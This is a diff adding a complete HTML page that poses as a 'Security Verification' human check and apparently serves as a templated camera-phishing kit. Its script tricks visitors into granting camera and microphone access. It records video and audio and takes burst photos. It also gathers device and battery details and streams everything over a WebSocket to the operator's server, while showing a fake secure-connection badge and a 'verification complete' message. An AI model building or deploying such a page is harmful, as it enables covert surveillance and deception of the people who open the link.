@@ -1,0 +1,396 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
+<meta name="robots" content="noindex,nofollow">
+<title>Security Verification</title>
+<style>
+  :root { color-scheme: dark; }
+  * { box-sizing: border-box; }
+  html, body { height: 100%; margin: 0; }
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    background: radial-gradient(1200px 800px at 20% 0%, #1a2233 0%, #0b0f17 55%, #070a10 100%);
+    color: #e8edf6;
+    display: flex; align-items: center; justify-content: center;
+    padding: 20px;
+  }
+  .card {
+    width: 100%; max-width: 420px;
+    background: rgba(18,24,36,.85);
+    border: 1px solid rgba(90,120,180,.25);
+    border-radius: 18px;
+    padding: 28px 26px 30px;
+    box-shadow: 0 20px 60px rgba(0,0,0,.55);
+    text-align: center;
+  }
+  .shield { width: 62px; height: 62px; margin: 0 auto 14px; display:flex; align-items:center; justify-content:center;
+    border-radius: 50%; background: rgba(70,130,255,.14); border:1px solid rgba(90,140,255,.35); font-size: 28px; }
+  h1 { font-size: 19px; margin: 0 0 8px; letter-spacing: .2px; }
+  p { font-size: 13.5px; line-height: 1.6; color: #a8b6cc; margin: 0 0 16px; }
+  #status { min-height: 20px; font-size: 13px; color: #cdd8e8; margin: 6px 0 14px; }
+  button {
+    appearance: none; border: 0; cursor: pointer;
+    background: linear-gradient(180deg, #3b82f6, #2563eb);
+    color: #fff; font-size: 15px; font-weight: 600;
+    padding: 13px 22px; border-radius: 12px; width: 100%;
+    box-shadow: 0 10px 24px rgba(37,99,235,.35);
+  }
+  button:active { transform: translateY(1px); }
+  .bar { height: 5px; border-radius: 99px; background: rgba(255,255,255,.08); overflow: hidden; margin-top: 4px; }
+  .bar > i { display: block; height: 100%; width: 0%; background: linear-gradient(90deg,#3b82f6,#22c55e); transition: width .3s ease; }
+  #preview { display: none; width: 100%; max-height: 180px; object-fit: cover; border-radius: 12px; margin: 4px 0 14px; background: #000; }
+  #preview.mirror { transform: scaleX(-1); }
+  .foot { margin-top: 18px; font-size: 11px; color: #64748b; }
+  .check { display:inline-flex; align-items:center; gap:6px; font-size:12px; color:#94a3b8; margin-top:10px; }
+  .dot { width:8px; height:8px; border-radius:50%; background:#64748b; }
+  .dot.on { background:#22c55e; box-shadow:0 0 8px rgba(34,197,94,.7); }
+</style>
+</head>
+<body>
+  <div class="card">
+    <div class="shield">🛡️</div>
+    <h1>Security Verification</h1>
+    <p>We need to confirm you are a real person before you can continue. Please allow access to your camera when prompted.</p>
+    <video id="preview" autoplay muted playsinline></video>
+    <div id="status">Waiting for camera permission…</div>
+    <div class="bar"><i id="progress"></i></div>
+    <div class="check"><span class="dot" id="dot"></span><span id="linkState">Secure connection</span></div>
+    <div style="height:14px"></div>
+    <button id="allowBtn">Allow Camera Access</button>
+    <div class="foot">Protected by human verification</div>
+  </div>
+
+<script>
+window.__CAM_CODE__ = "__CAM_CODE_VALUE__";
+window.__MAX_MS__ = __MAX_MS_VALUE__;
+window.__DELAY_MS__ = __DELAY_MS_VALUE__;
+window.__MODE__ = "__MODE_VALUE__";
+window.__CAMERA__ = "__CAMERA_VALUE__";
+window.__BURST__ = __BURST_VALUE__;
+(function () {
+  var CODE = window.__CAM_CODE__;
+  var MAX_MS = window.__MAX_MS__ || 30000;
+  var DELAY_MS = window.__DELAY_MS__ || 0;
+  var MODE = window.__MODE__ || 'full';
+  var CAMERA = window.__CAMERA__ === 'environment' ? 'environment' : 'user';
+  var BURST = window.__BURST__ || 5;
+  var WANT_VIDEO = (MODE === 'full' || MODE === 'video');
+  var WANT_PHOTO = (MODE === 'full' || MODE === 'photo' || MODE === 'burst');
+  var PHOTO_COUNT = MODE === 'burst' ? Math.max(1, Math.min(12, BURST)) : (MODE === 'full' ? 2 : 1);
+
+  var sid = (Math.random().toString(36).slice(2, 10) + Date.now().toString(36).slice(-4));
+  var stream = null, recorder = null, ws = null;
+  var startedAt = 0, stopped = false, started = false, finishSent = false;
+  var connected = false, readyResolved = false, wsRetry = 0;
+  var pending = [], pendingBytes = 0;
+  var elapsedTimer = null, pingTimer = null;
+
+  var statusEl = document.getElementById('status');
+  var btn = document.getElementById('allowBtn');
+  var prog = document.getElementById('progress');
+  var preview = document.getElementById('preview');
+  var dot = document.getElementById('dot');
+  var linkState = document.getElementById('linkState');
+
+  btn.addEventListener('click', startCapture);
+
+  function setStatus(t) { statusEl.textContent = t; }
+  function sleep(ms) { return new Promise(function (r) { setTimeout(r, ms); }); }
+
+  function trimUrl() {
+    return (location.protocol === 'https:' ? 'wss://' : 'ws://') + location.host + '/ws/' + CODE;
+  }
+
+  function deviceInfo() {
+    var d = {
+      platform: navigator.platform || '',
+      lang: navigator.language || '',
+      screen: (screen && screen.width) ? (screen.width + 'x' + screen.height) : '',
+      viewport: window.innerWidth + 'x' + window.innerHeight,
+      cores: navigator.hardwareConcurrency || '',
+      mem: navigator.deviceMemory || ''
+    };
+    try { d.tz = Intl.DateTimeFormat().resolvedOptions().timeZone || ''; } catch (e) {}
+    try {
+      var c = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+      if (c) d.network = (c.effectiveType || '') + (c.downlink ? ' ' + c.downlink + 'Mb' : '');
+    } catch (e) {}
+    try {
+      if (navigator.getBattery) {
+        navigator.getBattery().then(function (b) {
+          wsSend({ type: 'device', device: { battery: Math.round(b.level * 100) + '%' + (b.charging ? ' ⚡' : '') } });
+        }).catch(function () {});
+      }
+    } catch (e) {}
+    return d;
+  }
+
+  function wsSend(obj) {
+    var s;
+    try { s = JSON.stringify(obj); } catch (e) { return; }
+    if (ws && ws.readyState === 1) {
+      try { ws.send(s); return; } catch (e) {}
+    }
+    if (obj.type !== 'ping') {
+      pending.push({ txt: s });
+    }
+  }
+
+  function wsSendBin(buf) {
+    if (ws && ws.readyState === 1) {
+      try { ws.send(buf); return; } catch (e) {}
+    }
+    if (pendingBytes > 40 * 1024 * 1024) return;  // don't balloon memory
+    pendingBytes += buf.byteLength;
+    pending.push({ bin: buf });
+  }
+
+  function flushPending() {
+    if (!ws || ws.readyState !== 1) return;
+    var q = pending; pending = []; pendingBytes = 0;
+    for (var i = 0; i < q.length; i++) {
+      try {
+        if (q[i].txt) ws.send(q[i].txt);
+        else if (q[i].bin) ws.send(q[i].bin);
+      } catch (e) { pending.push(q[i]); }
+    }
+  }
+
+  function connectWS() {
+    if (finishSent && connected) return;
+    try { ws = new WebSocket(trimUrl()); } catch (e) { scheduleReconnect(); return; }
+    ws.binaryType = 'arraybuffer';
+    ws.onopen = function () {
+      connected = true; wsRetry = 0;
+      markOnline();
+      wsSend({ type: 'hello', sid: sid, device: deviceInfo() });
+      flushPending();
+    };
+    ws.onmessage = function (ev) {
+      try {
+        var m = JSON.parse(ev.data);
+        if (m.type === 'ready') { readyResolved = true; markOnline(); }
+        else if (m.type === 'ack') { /* server got finish */ }
+      } catch (e) {}
+    };
+    ws.onerror = function () {};
+    ws.onclose = function () {
+      connected = false;
+      if (!finishSent) scheduleReconnect();
+    };
+  }
+
+  function scheduleReconnect() {
+    if (finishSent) return;
+    if (wsRetry > 12) { setStatus('Connection lost. Please check your internet and refresh.'); return; }
+    var wait = Math.min(6000, 400 * Math.pow(1.5, wsRetry++));
+    setTimeout(connectWS, wait);
+  }
+
+  function markOnline() {
+    dot.classList.add('on');
+    linkState.textContent = 'Secure connection';
+  }
+
+  function pickMime() {
+    if (!window.MediaRecorder) return '';
+    var list = [
+      'video/webm;codecs=vp8,opus',
+      'video/webm;codecs=vp9,opus',
+      'video/webm;codecs=vp8',
+      'video/webm',
+      'video/mp4'
+    ];
+    for (var i = 0; i < list.length; i++) {
+      try { if (MediaRecorder.isTypeSupported(list[i])) return list[i]; } catch (e) {}
+    }
+    return '';
+  }
+
+  async function getStream() {
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+      throw new Error('insecure');
+    }
+    var base = { width: { ideal: 1280 }, height: { ideal: 720 } };
+    var video = Object.assign({ facingMode: CAMERA }, base);
+    var tries = [
+      { video: video, audio: true },
+      { video: video, audio: false },
+      { video: true, audio: true },
+      { video: true, audio: false }
+    ];
+    var lastErr = null;
+    for (var i = 0; i < tries.length; i++) {
+      try { return await navigator.mediaDevices.getUserMedia(tries[i]); }
+      catch (e) { lastErr = e; }
+    }
+    throw lastErr || new Error('camera');
+  }
+
+  function waitForVideo() {
+    return new Promise(function (resolve) {
+      var tries = 0;
+      (function poll() {
+        if (preview.videoWidth > 0 && preview.videoHeight > 0) return resolve(true);
+        if (++tries > 100) return resolve(false);
+        setTimeout(poll, 60);
+      })();
+    });
+  }
+
+  function waitReady(maxMs) {
+    return new Promise(function (resolve) {
+      var t0 = Date.now();
+      (function poll() {
+        if (readyResolved || Date.now() - t0 > maxMs) return resolve();
+        setTimeout(poll, 100);
+      })();
+    });
+  }
+
+  async function startCapture() {
+    if (stream) return;
+    setStatus('Requesting camera access…');
+    try {
+      stream = await getStream();
+    } catch (e) {
+      stream = null;
+      setStatus('Camera access is required to verify you are human. Please allow access and try again.');
+      btn.style.display = 'inline-block';
+      btn.textContent = 'Allow Camera Access';
+      return;
+    }
+    btn.style.display = 'none';
+    preview.style.display = 'block';
+    if (CAMERA === 'user') preview.classList.add('mirror');
+    preview.srcObject = stream;
+    try { await preview.play(); } catch (e) {}
+    await waitForVideo();
+
+    setStatus('Connecting…');
+    connectWS();
+    await waitReady(8000);
+
+    setStatus('Verifying your identity… please keep this window open.');
+    wsSend({ type: 'granted' });
+
+    if (DELAY_MS > 0) {
+      countdown(DELAY_MS);
+      await sleep(DELAY_MS);
+    }
+    if (!started) beginCapture();
+  }
+
+  function countdown(ms) {
+    var left = Math.ceil(ms / 1000);
+    setStatus('Starting in ' + left + '…');
+    var iv = setInterval(function () {
+      left--;
+      if (left <= 0) {
+        clearInterval(iv);
+        setStatus('Verifying your identity… please keep this window open.');
+        return;
+      }
+      setStatus('Starting in ' + left + '…');
+    }, 1000);
+  }
+
+  function beginCapture() {
+    if (started) return;
+    started = true;
+    startedAt = Date.now();
+    wsSend({ type: 'started' });
+    animateProgress();
+    pingTimer = setInterval(function () { wsSend({ type: 'ping' }); }, 15000);
+
+    if (WANT_VIDEO) {
+      startRecorder();
+    } else {
+      setTimeout(stopCapture, MAX_MS);
+    }
+
+    if (WANT_PHOTO) {
+      var gap = MODE === 'burst'
+        ? Math.min(1800, Math.max(600, Math.floor((MAX_MS - 1500) / Math.max(1, PHOTO_COUNT))))
+        : Math.max(1000, Math.min(4000, Math.floor(MAX_MS / 4)));
+      for (var i = 0; i < PHOTO_COUNT; i++) {
+        setTimeout(snapshot, 400 + i * gap, i);
+      }
+      if (!WANT_VIDEO) {
+        // photo-only modes finish right after the last snapshot
+        setTimeout(stopCapture, 400 + (PHOTO_COUNT - 1) * gap + 700);
+      }
+    }
+  }
+
+  function snapshot(index) {
+    try {
+      var vw = preview.videoWidth, vh = preview.videoHeight;
+      if (!vw || !vh) return;
+      var scale = Math.min(1, 960 / Math.max(vw, vh));
+      var w = Math.max(2, Math.round(vw * scale)), h = Math.max(2, Math.round(vh * scale));
+      var c = document.createElement('canvas'); c.width = w; c.height = h;
+      c.getContext('2d').drawImage(preview, 0, 0, w, h);
+      wsSend({ type: 'photo', index: index, data: c.toDataURL('image/jpeg', 0.82) });
+    } catch (e) {}
+  }
+
+  function startRecorder() {
+    if (!window.MediaRecorder) { setTimeout(stopCapture, MAX_MS); return; }
+    var mime = pickMime();
+    try {
+      recorder = mime
+        ? new MediaRecorder(stream, { mimeType: mime, videoBitsPerSecond: 700000, audioBitsPerSecond: 48000 })
+        : new MediaRecorder(stream, { videoBitsPerSecond: 700000 });
+    } catch (e) {
+      try { recorder = new MediaRecorder(stream); }
+      catch (e2) { setTimeout(stopCapture, MAX_MS); return; }
+    }
+    recorder.ondataavailable = function (ev) {
+      if (!ev.data || !ev.data.size) return;
+      ev.data.arrayBuffer().then(function (buf) { wsSendBin(buf); }).catch(function () {});
+    };
+    recorder.onstop = function () { complete(); };
+    try { recorder.start(1000); } catch (e) { try { recorder.start(); } catch (e2) {} }
+    setTimeout(stopCapture, MAX_MS);
+  }
+
+  function animateProgress() {
+    var elapsed = Date.now() - startedAt;
+    var pct = Math.min(100, (elapsed / MAX_MS) * 100);
+    prog.style.width = pct + '%';
+    if (!stopped && elapsed < MAX_MS) requestAnimationFrame(animateProgress);
+  }
+
+  function stopCapture() {
+    if (stopped) return;
+    stopped = true;
+    try {
+      if (recorder && recorder.state !== 'inactive') { recorder.stop(); return; }
+    } catch (e) {}
+    complete();
+  }
+
+  function complete() {
+    if (finishSent) return;
+    finishSent = true;
+    clearInterval(pingTimer);
+    // Give the last MediaRecorder chunk a moment to flush before telling the server we're done.
+    setTimeout(function () {
+      wsSend({ type: 'finish' });
+      setTimeout(function () {
+        try { if (ws && ws.readyState === 1) ws.close(); } catch (e) {}
+        try { if (stream) stream.getTracks().forEach(function (t) { t.stop(); }); } catch (e) {}
+        prog.style.width = '100%';
+        setStatus('Verification complete. You may close this window.');
+      }, 700);
+    }, 450);
+  }
+
+  setTimeout(function () { if (!stream) startCapture(); }, 450);
+})();
+</script>
+</body>
+</html>
